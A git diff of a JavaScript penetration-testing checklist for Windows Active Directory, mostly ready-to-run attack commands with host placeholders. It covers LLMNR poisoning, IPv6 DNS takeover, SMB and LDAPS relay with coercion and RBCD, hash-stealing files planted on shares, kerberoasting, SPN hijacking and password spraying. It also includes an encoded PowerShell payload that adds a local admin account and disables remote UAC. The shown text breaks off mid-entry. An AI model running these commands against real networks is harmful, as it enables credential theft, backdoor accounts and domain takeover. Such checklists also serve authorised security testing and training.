@@ -3,7 +3,7 @@ checklist["windows_ad"] = [
         chapter: "1. Preparation",
         checks: [
             {
-                title: "Network - Detect & add networks (responder, ip route, nmap)",
+                title: "Detect & add networks (responder, ip route, nmap)",
                 description: "Find reachable subnets and hosts, add routes and sweep them.",
                 code: ``,
                 code_language: bash,
@@ -49,7 +49,7 @@ done`
                 ]
             },
             {
-                title: "SMB - Hosts file, krb5.conf & relay list (nxc)",
+                title: "Hosts file, krb5.conf & relay list (nxc)",
                 description: "Generate /etc/hosts, krb5.conf and a relay target list with nxc.",
                 code: `# 1. Append the hostname/FQDN of the target (DC) to /etc/hosts
 nxc smb {{RHOST}} --generate-hosts-file /etc/hosts
@@ -69,7 +69,116 @@ nxc smb {{RHOST}} --gen-relay-list relay_list.txt
         chapter: "2. AD status: no usernames, no passwords",
         checks: [
             {
-                title: "SMB - Anonymous SMB enumeration (nxc)",
+                title: "IPv6 DNS takeover (mitm6, ntlmrelayx.py)",
+                description: "Become the clients' IPv6 DNS server (mitm6) and relay to LDAPS.",
+                code_language: bash,
+                code: `# Requirements:
+# - Your machine is on the internal AD network
+# - IPv6 enabled on clients (default) and rogue DHCPv6 not blocked
+# - Warning: max. 5 minutes per run - it can disrupt client connectivity
+
+# Reference: https://github.com/dirkjanm/mitm6
+
+# 1. Terminal 1: relay to LDAPS on the DC + fake WPAD (dump in ./loot)
+ntlmrelayx.py -6 -t ldaps://{{RHOST}} -wh 'testfakepad'.'{{DOMAIN}}'.'{{ROOTDNS}}' -l loot
+
+# 1a. Or relay to plain LDAP when LDAPS is not available
+ntlmrelayx.py -6 -t ldap://{{RHOST}} -wh 'testfakepad'.'{{DOMAIN}}'.'{{ROOTDNS}}' -l loot
+
+# 2. Terminal 2: mitm6 becomes the clients' DNS server
+mitm6 -d '{{DOMAIN}}'.'{{ROOTDNS}}'
+
+# 3. Wait for a client to renew (e.g. reboot), then check ./loot
+<...>`
+            },
+            {
+                title: "LLMNR poisoning (responder)",
+                description: "Poison LLMNR/NBT-NS and capture NTLMv2 hashes.",
+                code_language: bash,
+                code: `# Requirements:
+# - this can be ran if your machine is part of the internal AD network
+# - it won't work if LLMNR and NBT-NS is disabled in the network
+
+# Reference: https://tcm-sec.com/llmnr-poisoning-and-how-to-prevent-it/
+
+# 1. Start responder to poison LLMNR/NBT-NS requests and capture the hashes
+# Note: SMB and HTTP must be On in Responder.conf (Off only when relaying)
+responder -I {{NIC}} -Pv
+
+# 2. Wait, or browse to a non-existent share from a workstation
+# Note: crack the captured NTLMv2 hashes offline with hashcat mode 5600
+...
+`
+            },
+            {
+                title: "SMB relay attack (responder, ntlmrelayx.py)",
+                description: "Relay captured authentications to hosts without SMB signing.",
+                code_language: bash,
+                code: `# Requirements:
+# - Your machine is on the internal AD network
+# - Targets with SMB signing disabled (or enabled but not required)
+# - Responder's SMB/HTTP servers Off (ntlmrelayx needs those ports)
+
+# Reference: https://tcm-sec.com/smb-relay-attacks-and-how-to-prevent-them/
+
+# 1. Check SMB signing (not required = relayable)
+nmap --script=smb2-security-mode.nse -p445 {{RHOST}}
+
+# 2. Put all relayable hosts in targets.txt, one IP address per line
+# Note: nxc --gen-relay-list (Preparation) does this for a subnet
+...
+
+# 3. Start responder (SMB and HTTP Off in Responder.conf)
+responder -I {{NIC}} -Pv
+
+# 4. Start ntlmrelayx: relays to targets.txt
+# Note: dumps SAM where the relayed user is local admin
+sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server # this will dump the SAM hashes
+
+# 4a. Or run a command: adds local admin tempUserG:DiffPword951
+# and disables remote UAC (LocalAccountTokenFilterPolicy=1)
+sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server -c "powershell -enc bgBlAHQAIAB1AHMAZQByACAAIgB0AGUAbQBwAFUAcwBlAHIARwAiACAAIgBEAGkAZgBmAFAAdwBvAHIAZAA5ADUAMQAiACAALwBhAGQAZAAgADsAIABuAGUAdAAgAGwAbwBjAGEAbABnAHIAbwB1AHAAIABBAGQAbQBpAG4AaQBzAHQAcgBhAHQAbwByAHMAIAAiAHQAZQBtAHAAVQBzAGUAcgBHACIAIAAvAGEAZABkACAAOwAgAHIAZQBnACAAYQBkAGQAIAAiAEgASwBMAE0AXABTAE8ARgBUAFcAQQBSAEUAXABNAGkAYwByAG8AcwBvAGYAdABcAFcAaQBuAGQAbwB3AHMAXABDAHUAcgByAGUAbgB0AFYAZQByAHMAaQBvAG4AXABQAG8AbABpAGMAaQBlAHMAXABTAHkAcwB0AGUAbQAiACAALwB2ACAATABvAGMAYQBsAEEAYwBjAG8AdQBuAHQAVABvAGsAZQBuAEYAaQBsAHQAZQByAFAAbwBsAGkAYwB5ACAALwB0ACAAUgBFAEcAXwBEAFcATwBSAEQAIAAvAGQAIAAxACAALwBmAA=="`
+            },
+            {
+                title: "NTLMv2 hash theft via writable share (ntlm_theft, responder)",
+                description: "Drop hash-stealing files on a writable share and capture NTLMv2 hashes.",
+                code: ``,
+                code_language: bash,
+                command_list: [
+                    {
+                        "description": "ntlm_theft + smbclient (null/guest write access)",
+                        "command": `# 1. Generate all payload types (.lnk, .scf, .url, ...)
+python3 ntlm_theft.py -g all -s {{LHOST}} -f malicious
+
+# 2. Connect to the writable share
+smbclient //{{RHOST}}/DocumentsShare
+smbclient //{{RHOST}}/DocumentsShare -U guest% -N
+smbclient //{{RHOST}}/DocumentsShare -U guest%''
+
+# 3. In smbclient (from the payload folder): upload all
+smb: \\> prompt off;
+smb: \\> mput *
+
+# 4. Capture the NTLMv2 hashes with responder when a user browses the share
+responder -I {{NIC}} -Pv
+
+# 4a. Or analyze mode (the payloads connect to you directly)
+responder -I {{NIC}} -A -v
+`
+                    },
+                    {
+                        "description": "nxc drop-library-ms module (valid credentials)",
+                        "command": `# 1. Create a .library-ms file pointing to your machine on the writable shares
+# Note: capture the hashes with responder (see the previous entry)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M drop-library-ms -o NAME=FILE_TEST SERVER={{LHOST}}
+
+# 2. Remove the file again when you are done
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M drop-library-ms -o NAME=FILE_TEST SERVER={{LHOST}} CLEANUP=True`
+                    },
+                ]
+            },
+            {
+                title: "Anonymous SMB enumeration (nxc)",
                 description: "Can a null session or guest list and read shares?",
                 code: `# 1. List the shares with a null session (empty username and password)
 nxc smb {{RHOST}} -u '' -p '' --shares
@@ -81,7 +190,7 @@ nxc smb {{RHOST}} -u 'guest' -p '' --shares
                 code_language: bash,
             },
             {
-                title: "SMB - RID bruteforce (ridenum.py, nxc)",
+                title: "RID bruteforce (ridenum.py, nxc)",
                 description: "Build a user list by brute-forcing RIDs (null or guest session).",
                 code: `# 1. Brute-force RIDs 500 - 50000 with a null session (ridenum.py)
 ridenum.py {{RHOST}} 500 50000
@@ -96,7 +205,7 @@ nxc smb {{RHOST}} -u 'Guest' -p '' --rid-brute`,
                 code_language: bash,
             },
             {
-                title: "RPC - Anonymous RPC enumeration (rpcclient)",
+                title: "Anonymous RPC enumeration (rpcclient)",
                 description: "Connect to RPC with a null or guest session to enumerate domain users, groups and user details.",
                 code: `# 1. Connect with a null session (empty username, no password)
 rpcclient -U '' -N {{RHOST}}
@@ -124,7 +233,7 @@ rpcclient $> queryuser 0x458
                 code_language: bash,
             },
             {
-                title: "LDAP - Anonymous LDAP enumeration (ldapsearch)",
+                title: "Anonymous LDAP enumeration (ldapsearch)",
                 description: "Anonymous LDAP bind allowed? Dump the directory (users, passwords in attributes).",
                 code: `# 1. Get the base DN (anonymous)
 ldapsearch -H ldap://{{RHOST}} -x -s base namingContexts
@@ -145,7 +254,7 @@ ldapsearch -H ldap://{{RHOST}} -x -b "DC={{DOMAIN}},DC={{ROOTDNS}}"
                 code_language: bash,
             },
             {
-                title: "Kerberos - Kerberos username enumeration (kerbrute)",
+                title: "Kerberos username enumeration (kerbrute)",
                 description: "Find valid usernames via Kerberos pre-auth (no lockouts).",
                 code: ``,
                 code_language: bash,
@@ -186,122 +295,13 @@ python3 ADUserGen/AD_usernames_generator.py -u users.txt -o possible_users.txt
                     },
                 ]
             },
-            {
-                title: "LLMNR - LLMNR poisoning (responder)",
-                description: "Poison LLMNR/NBT-NS and capture NTLMv2 hashes.",
-                code_language: bash,
-                code: `# Requirements:
-- this can be ran if your machine is part of the internal AD network
-- it won't work if LLMNR and NBT-NS is disabled in the network
-
-# Reference: https://tcm-sec.com/llmnr-poisoning-and-how-to-prevent-it/
-
-# 1. Start responder to poison LLMNR/NBT-NS requests and capture the hashes
-# Note: SMB and HTTP must be On in Responder.conf (Off only when relaying)
-responder -I {{NIC}} -Pv
-
-# 2. Wait, or browse to a non-existent share from a workstation
-# Note: crack the captured NTLMv2 hashes offline with hashcat mode 5600
-...
-`
-            },
-            {
-                title: "SMB - SMB relay attack",
-                description: "Relay captured authentications to hosts without SMB signing.",
-                code_language: bash,
-                code: `# Requirements:
-# - Your machine is on the internal AD network
-# - Targets with SMB signing disabled (or enabled but not required)
-# - Responder's SMB/HTTP servers Off (ntlmrelayx needs those ports)
-
-# Reference: https://tcm-sec.com/smb-relay-attacks-and-how-to-prevent-them/
-
-# 1. Check SMB signing (not required = relayable)
-nmap --script=smb2-security-mode.nse -p445 {{RHOST}}
-
-# 2. Put all relayable hosts in targets.txt, one IP address per line
-# Note: nxc --gen-relay-list (Preparation) does this for a subnet
-...
-
-# 3. Start responder (SMB and HTTP Off in Responder.conf)
-responder -I {{NIC}} -Pv
-
-# 4. Start ntlmrelayx: relays to targets.txt
-# Note: dumps SAM where the relayed user is local admin
-sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server # this will dump the SAM hashes
-
-# 4a. Or run a command: adds local admin tempUserG:DiffPword951
-# and disables remote UAC (LocalAccountTokenFilterPolicy=1)
-sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server -c "powershell -enc bgBlAHQAIAB1AHMAZQByACAAIgB0AGUAbQBwAFUAcwBlAHIARwAiACAAIgBEAGkAZgBmAFAAdwBvAHIAZAA5ADUAMQAiACAALwBhAGQAZAAgADsAIABuAGUAdAAgAGwAbwBjAGEAbABnAHIAbwB1AHAAIABBAGQAbQBpAG4AaQBzAHQAcgBhAHQAbwByAHMAIAAiAHQAZQBtAHAAVQBzAGUAcgBHACIAIAAvAGEAZABkACAAOwAgAHIAZQBnACAAYQBkAGQAIAAiAEgASwBMAE0AXABTAE8ARgBUAFcAQQBSAEUAXABNAGkAYwByAG8AcwBvAGYAdABcAFcAaQBuAGQAbwB3AHMAXABDAHUAcgByAGUAbgB0AFYAZQByAHMAaQBvAG4AXABQAG8AbABpAGMAaQBlAHMAXABTAHkAcwB0AGUAbQAiACAALwB2ACAATABvAGMAYQBsAEEAYwBjAG8AdQBuAHQAVABvAGsAZQBuAEYAaQBsAHQAZQByAFAAbwBsAGkAYwB5ACAALwB0ACAAUgBFAEcAXwBEAFcATwBSAEQAIAAvAGQAIAAxACAALwBmAA=="`
-            },
-            {
-                title: "DNS - IPv6 DNS takeover",
-                description: "Become the clients' IPv6 DNS server (mitm6) and relay to LDAPS.",
-                code_language: bash,
-                code: `# Requirements:
-# - Your machine is on the internal AD network
-# - IPv6 enabled on clients (default) and rogue DHCPv6 not blocked
-# Warning: max. 5 minutes per run - it can disrupt client connectivity
-
-# Reference: https://github.com/dirkjanm/mitm6
-
-# 1. Terminal 1: relay to LDAPS on the DC + fake WPAD (dump in ./loot)
-ntlmrelayx.py -6 -t ldaps://{{RHOST}} -wh 'testfakepad'.'{{DOMAIN}}'.'{{ROOTDNS}}' -l loot
-
-# 1a. Or relay to plain LDAP when LDAPS is not available
-ntlmrelayx.py -6 -t ldap://{{RHOST}} -wh 'testfakepad'.'{{DOMAIN}}'.'{{ROOTDNS}}' -l loot
-
-# 2. Terminal 2: mitm6 becomes the clients' DNS server
-mitm6 -d '{{DOMAIN}}'.'{{ROOTDNS}}'
-
-# 3. Wait for a client to renew (e.g. reboot), then check ./loot
-<...>`
-            },
-            {
-                title: "SMB - NTLMv2 hash theft via writable share (ntlm_theft + responder)",
-                description: "Drop hash-stealing files on a writable share and capture NTLMv2 hashes.",
-                code: ``,
-                code_language: bash,
-                command_list: [
-                    {
-                        "description": "ntlm_theft + smbclient (null/guest write access)",
-                        "command": `# 1. Generate all payload types (.lnk, .scf, .url, ...)
-python3 ntlm_theft.py -g all -s {{LHOST}} -f malicious
-
-# 2. Connect to the writable share
-smbclient //{{RHOST}}/DocumentsShare
-smbclient //{{RHOST}}/DocumentsShare -U guest% -N
-smbclient //{{RHOST}}/DocumentsShare -U guest%''
-
-# 3. In smbclient (from the payload folder): upload all
-smb: \\> prompt off;
-smb: \\> mput *
-
-# 4. Capture the NTLMv2 hashes with responder when a user browses the share
-responder -I {{NIC}} -Pv
-
-# 4a. Or analyze mode (the payloads connect to you directly)
-responder -I {{NIC}} -A -v
-`
-                    },
-                    {
-                        "description": "nxc drop-library-ms module (valid credentials)",
-                        "command": `# 1. Create a .library-ms file pointing to your machine on the writable shares
-# Note: capture the hashes with responder (see the previous entry)
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M drop-library-ms -o NAME=FILE_TEST SERVER={{LHOST}}
-
-# 2. Remove the file again when you are done
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M drop-library-ms -o NAME=FILE_TEST SERVER={{LHOST}} CLEANUP=True`
-                    },
-                ]
-            },
         ]
     },
     {
         chapter: "3. AD status: valid usernames, no passwords",
         checks: [
             {
-                title: "Kerberos - AS-REP roasting (DONT_REQ_PREAUTH)",
+                title: "AS-REP roasting (DONT_REQ_PREAUTH, impacket, nxc, kerbrute)",
                 description: "Roast users without Kerberos pre-auth and crack offline.",
                 code: `# 1. AS-REP roast users.txt (no password needed)
 GetNPUsers.py '{{DOMAIN}}'.'{{ROOTDNS}}'/ -usersfile users.txt -format hashcat -outputfile asreproast.txt
@@ -315,7 +315,7 @@ kerbrute userenum --domain '{{DOMAIN}}'.'{{ROOTDNS}}' --dc {{RHOST}} users.txt -
                 code_language: bash,
             },
             {
-                title: "SMB - password spraying (common passwords)",
+                title: "Password spraying (nxc)",
                 description: "Spray common passwords and username-based passwords against your user list over SMB with nxc.",
                 code: `# Warning: check the lockout policy first and stay below it
 
@@ -336,7 +336,7 @@ nxc smb {{RHOST}} -u users.txt -p users-uppercase.txt
                 code_language: bash,
             },
             {
-                title: "SMB - Password spraying (cewl, keywords & seasons)",
+                title: "Password spraying (cewl, keywords & seasons)",
                 description: "Spray passwords from the website or season/year combinations.",
                 code: ``,
                 code_language: bash,
@@ -388,32 +388,21 @@ nxc smb {{RHOST}} -u users.txt -p kw_seasons.txt`
         chapter: "4. AD status: valid credentials (low-privileged user)",
         checks: [
             {
-                title: "LDAP - User list, password policy & domain SID (nxc)",
+                title: "Initial enumeration checks (nxc)",
                 description: "Export all users, the password policy and the domain SID.",
-                code: `# 1. users.txt, password policy and domain SID
-nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --users-export users.txt --pass-pol --get-sid
+                code: `# 1. Gather domain functional level
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --query "(objectClass=domainDNS)" "msDS-Behavior-Version"
 
-# 2. Users with badPwdCount and description (check before spraying)
+# 2. Gather users, pass-pol and domain SID
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --users-export users.txt --pass-pol --get-sid 
+
+# 3. Users with badPwdCount and description (check before spraying)
 nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --users
 `,
                 code_language: bash,
             },
             {
-                title: "LDAP - BloodHound collection (bloodhound-python, nxc, rusthound-ce)",
-                description: "Collect BloodHound data and find attack paths from your users.",
-                code: `# 1. Collect all data with bloodhound-python (BloodHound CE format)
-bloodhound-python -v -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -dc '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -ns {{NAMESERVER}} -c All
-
-# 1a. Or collect with nxc (BloodHound CE format)
-nxc ldap '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWORD}}' --bloodhound --collection All --dns-server {{NAMESERVER}}
-
-# 1b. Or collect with rusthound-ce (-z zips the output)
-# Note: import in BloodHound CE, mark owned users, check their paths
-rusthound-ce --domain '{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWORD}}' -z`,
-                code_language: bash,
-            },
-            {
-                title: "LDAP/ADWS - Domain dump (adwsdomaindump, ldapdomaindump)",
+                title: "ADWS/ LDAP - Domain dump (adwsdomaindump, ldapdomaindump)",
                 description: "Dump users, groups, computers and policies to readable files.",
                 code: ``,
                 code_language: bash,
@@ -452,60 +441,21 @@ ldapdomaindump -u '{{DOMAIN}}'.'{{ROOTDNS}}'\\\\'{{USERNAME}}' -p '{{PASSWORD}}'
                 ]
             },
             {
-                title: "Multiple - enum4linux (authenticated)",
-                description: "Users, groups, shares, password policy and OS info in one run.",
-                code: `# 1. Run all enumeration modules (-A) with credentials
-enum4linux-ng -A -u '{{DOMAIN}}'/'{{USERNAME}}' -p '{{PASSWORD}}' {{RHOST}}`,
+                title: "BloodHound collection (bloodhound-python, nxc, rusthound-ce)",
+                description: "Collect BloodHound data and find attack paths from your users.",
+                code: `# 1. Collect all data with bloodhound-python (BloodHound CE format)
+bloodhound-python -v -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -dc '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -ns {{NAMESERVER}} -c All
+
+# 1a. Or collect with nxc (BloodHound CE format)
+nxc ldap '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWORD}}' --bloodhound --collection All --dns-server {{NAMESERVER}}
+
+# 1b. Or collect with rusthound-ce (-z zips the output)
+# Note: import in BloodHound CE, mark owned users, check their paths
+rusthound-ce --domain '{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWORD}}' -z`,
                 code_language: bash,
             },
             {
-                title: "SMB - Authenticated share enumeration (nxc, smbcacls, smbclient)",
-                description: "List, spider and download your accessible shares; check permissions.",
-                code: ``,
-                code_language: bash,
-                command_list: [
-                    {
-                        "description": "nxc - list shares & spider their contents",
-                        "command": `# 1. List the shares and your access (READ/WRITE) on each of them
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares
-
-# 2. List all files on readable shares (spider_plus, JSON output)
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares -M 'spider_plus' -o OUTPUT_FOLDER=./`
-                    },
-                    {
-                        "description": "smbcacls - permissions on the SYSVOL scripts folder",
-                        "command": `# 1. Show the ACL of the scripts folder in SYSVOL
-# Note: write access? Plant a logon script (bloodyAD scriptPath)
-smbcacls //{{RHOST}}/SYSVOL '{{DOMAIN}}.{{ROOTDNS}}\\scripts' -U '{{USERNAME}}%{{PASSWORD}}'`
-                    },
-                    {
-                        "description": "smbclient - browse, download & upload",
-                        "command": `# 1. Connect to a share
-smbclient //{{RHOST}}/{{SHARE}} -U '{{USERNAME}}'%'{{PASSWORD}}'
-
-# 2. Optional: download the share recursively
-recurse ON;
-prompt OFF;
-mget *;
-
-# 3. Optional: download a single file (inside the smbclient session)
-get <file.txt>
-
-# 4. Optional: upload a single file to the share (inside the smbclient session)
-put <file.txt>
-`
-                    },
-                ]
-            },
-            {
-                title: "DNS - Dump AD DNS records (adidnsdump)",
-                description: "Dump all AD DNS records - find hidden hosts.",
-                code: `# 1. All DNS records to CSV (-r resolves hidden records)
-adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile dns_records.csv -r`,
-                code_language: bash,
-            },
-            {
-                title: "Multiple - Quick-win vulnerability checks (nxc)",
+                title: "Quick-win vulnerabilities (nxc)",
                 description: "Check for known vulnerabilities with nxc modules (detection only).",
                 code: ``,
                 code_language: bash,
@@ -553,7 +503,7 @@ bloodyAD -k ccache=./ryan.ccache -u ryan.brooks --dc-ip {{RHOST}} --host {{HOSTN
                 ]
             },
             {
-                title: "Kerberos - Kerberoasting (GetUserSPNs.py, nxc)",
+                title: "Kerberoasting (GetUserSPNs.py, nxc)",
                 description: "Request tickets for accounts with an SPN and crack them offline.",
                 code: `# 1. Request TGS tickets for all kerberoastable accounts (impacket)
 GetUserSPNs.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}' -dc-ip {{RHOST}} -request -outputfile hashes.kerberoast
@@ -564,7 +514,7 @@ nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --kerberoast kerberoast.t
                 code_language: bash,
             },
             {
-                title: "AD CS - Vulnerable certificate templates (certipy)",
+                title: "ESC vulnerabilities (certipy)",
                 description: "Find vulnerable certificate templates and CAs (ESC1, ESC8, ...).",
                 code: `# 1. Vulnerable templates and CAs (saved to text/JSON)
 # Note: the ESC number in the output tells you which AD CS attack to use
@@ -575,7 +525,92 @@ certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {
                 code_language: bash,
             },
             {
-                title: "LDAP - Writable objects & attributes (bloodyAD)",
+                title: "Authenticated share enumeration (nxc, smbcacls, smbclient)",
+                description: "List, spider and download your accessible shares; check permissions.",
+                code: ``,
+                code_language: bash,
+                command_list: [
+                    {
+                        "description": "nxc - list shares & spider their contents",
+                        "command": `# 1. List the shares and your access (READ/WRITE) on each of them
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares
+
+# 2. List all files on readable shares (spider_plus, JSON output)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares -M 'spider_plus' -o OUTPUT_FOLDER=./`
+                    },
+                    {
+                        "description": "smbcacls - permissions on the SYSVOL scripts folder",
+                        "command": `# 1. Show the ACL of the scripts folder in SYSVOL
+# Note: write access? Plant a logon script (bloodyAD scriptPath)
+smbcacls //{{RHOST}}/SYSVOL '{{DOMAIN}}.{{ROOTDNS}}\\scripts' -U '{{USERNAME}}%{{PASSWORD}}'`
+                    },
+                    {
+                        "description": "smbclient - browse, download & upload",
+                        "command": `# 1. Connect to a share
+smbclient //{{RHOST}}/{{SHARE}} -U '{{USERNAME}}'%'{{PASSWORD}}'
+
+# 2. Optional: download the share recursively
+recurse ON;
+prompt OFF;
+mget *;
+
+# 3. Optional: download a single file (inside the smbclient session)
+get <file.txt>
+
+# 4. Optional: upload a single file to the share (inside the smbclient session)
+put <file.txt>
+`
+                    },
+                ]
+            },
+            {
+                title: "SMB relay to LDAPS with coercion (coerce_plus, ntlmrelayx.py, RBCD)",
+                description: "Coerce + relay to LDAPS to set RBCD, then impersonate Administrator.",
+                code_language: bash,
+                code: `# Summary: ntlmrelayx creates a computer account with RBCD on the coerced host,
+# so the new account can impersonate any user on that machine via S4U2Proxy
+
+# Requirements:
+# - LDAP signing and channel binding must be disabled/not enforced on the DC
+# - Machine Account Quota > 0 (default 10)
+# - LDAPS on the DC (needed to create computer accounts)
+# - RBCD is set on the relayed machine only
+# - Impersonated user not in Protected Users / not 'sensitive'
+
+# Reference: https://labs.jumpsec.com/ntlm-relaying-making-the-old-new-again/ - # LDAP Signing - RBCD
+
+# 1. Check the Machine Account Quota of the domain (must be > 0)
+nxc ldap {{DOMAIN}}.{{ROOTDNS}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M maq
+
+# 2. Terminal 1: relay to LDAPS (--delegate-access = account + RBCD)
+impacket-ntlmrelayx -t ldaps://{{DOMAIN}}.{{ROOTDNS}} --delegate-access --remove-mic -smb2support
+
+# 3. Terminal 2: coerce the target machine to authenticate to your listener
+nxc smb {{TARGET_HOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -M coerce_plus -o LISTENER={{LHOST}}
+
+# Expected output from ntlmrelayx:
+# [*] (SMB): Authenticating against ldaps://{{DOMAIN}}.{{ROOTDNS}} SUCCEED
+# [*] Adding new computer with username: XXXXXXXX$ and password: YYYYYYYY result: OK
+# [*] Delegation rights modified succesfully!
+# [*] XXXXXXXX$ can now impersonate users on {{TARGET_NAME}}$ via S4U2Proxy
+
+# 4. CIFS ticket as Administrator, with the new computer account
+impacket-getST -spn 'cifs/{{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}' -impersonate "Administrator" '{{DOMAIN}}'/'{{NEW_COMPUTER}}$':'{{NEW_PASSWORD}}' -dc-ip {{RHOST}}
+
+# 5. Use the ticket (e.g. nxc or psexec.py)
+export KRB5CCNAME=Administrator@{{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}@{{DOMAIN}}.{{ROOTDNS}}.ccache
+nxc smb {{target_hostname}} --use-kcache
+psexec.py -k {{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}`
+            },
+            {
+                title: "Dump AD DNS records (adidnsdump)",
+                description: "Dump all AD DNS records - find hidden hosts.",
+                code: `# 1. All DNS records to CSV (-r resolves hidden records)
+adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile dns_records.csv -r`,
+                code_language: bash,
+            },
+            {
+                title: "Writable objects & attributes (bloodyAD)",
                 description: "Find writable AD objects/attributes and abuse them (e.g. logon script).",
                 code: `# 1. List all objects and attributes your user has write access to
 bloodyAD -u {{USERNAME}} -p '{{PASSWORD}}' -d {{DOMAIN}}.{{ROOTDNS}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} get writable --detail
@@ -586,7 +621,7 @@ bloodyAD -u {{USERNAME}} -p '{{PASSWORD}}' -d {{DOMAIN}}.{{ROOTDNS}} --host {{HO
                 code_language: bash,
             },
             {
-                title: "MSSQL - Enumeration & exploitation (mssqlclient.py)",
+                title: "Enumeration & exploitation (mssqlclient.py)",
                 description: "MSSQL: capture the service hash, impersonate, run commands, linked servers.",
                 code: ``,
                 code_language: bash,
@@ -663,46 +698,7 @@ EXEC ('SELECT 1') AT [SQL07]
                 ]
             },
             {
-                title: "SMB - SMB relay to LDAPS with coercion (coerce_plus, ntlmrelayx, RBCD)",
-                description: "Coerce + relay to LDAPS to set RBCD, then impersonate Administrator.",
-                code_language: bash,
-                code: `# Summary: ntlmrelayx creates a computer account with RBCD on the coerced host,
-# so the new account can impersonate any user on that machine via S4U2Proxy
-
-# Requirements:
-# - LDAP signing and channel binding must be disabled/not enforced on the DC
-# - Machine Account Quota > 0 (default 10)
-# - LDAPS on the DC (needed to create computer accounts)
-# - RBCD is set on the relayed machine only
-# - Impersonated user not in Protected Users / not 'sensitive'
-
-# Reference: https://labs.jumpsec.com/ntlm-relaying-making-the-old-new-again/ - # LDAP Signing - RBCD
-
-# 1. Check the Machine Account Quota of the domain (must be > 0)
-nxc ldap {{DOMAIN}}.{{ROOTDNS}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M maq
-
-# 2. Terminal 1: relay to LDAPS (--delegate-access = account + RBCD)
-impacket-ntlmrelayx -t ldaps://{{DOMAIN}}.{{ROOTDNS}} --delegate-access --remove-mic -smb2support
-
-# 3. Terminal 2: coerce the target machine to authenticate to your listener
-nxc smb {{TARGET_HOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -M coerce_plus -o LISTENER={{LHOST}}
-
-# Expected output from ntlmrelayx:
-# [*] (SMB): Authenticating against ldaps://{{DOMAIN}}.{{ROOTDNS}} SUCCEED
-# [*] Adding new computer with username: XXXXXXXX$ and password: YYYYYYYY result: OK
-# [*] Delegation rights modified succesfully!
-# [*] XXXXXXXX$ can now impersonate users on {{TARGET_NAME}}$ via S4U2Proxy
-
-# 4. CIFS ticket as Administrator, with the new computer account
-impacket-getST -spn 'cifs/{{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}' -impersonate "Administrator" '{{DOMAIN}}'/'{{NEW_COMPUTER}}$':'{{NEW_PASSWORD}}' -dc-ip {{RHOST}}
-
-# 5. Use the ticket (e.g. nxc or psexec.py)
-export KRB5CCNAME=Administrator@{{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}@{{DOMAIN}}.{{ROOTDNS}}.ccache
-nxc smb {{target_hostname}} --use-kcache
-psexec.py -k {{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}`
-            },
-            {
-                title: "LDAP - SPN Hijacking",
+                title: "SPN Hijacking (findDelegation.py)",
                 description: "Move a delegated SPN to the DC and get a ticket for it as Administrator.",
                 code: ``,
                 code_language: bash,
@@ -770,13 +766,31 @@ impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate
                     },
                 ]
             },
+            {
+                title: "Domain enumeration (adcheck, linwinpwn)",
+                description: "Utilize tooling for a complete AD enumeration check.",
+                code: ``,
+                code_language: bash,
+                command_list: [
+                    {
+                        "description": "adcheck",
+                        "command": `# 1. run adcheck, output as HTML
+adcheck -d '{{DOMAIN}}.{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWORD}}' --dc-ip '{{RHOST}}' -o html`
+                    },
+                    {
+                        "description": "linwinpwn",
+                        "command": `# 1. Automatic enumeration, authenticated (also hash/ticket)
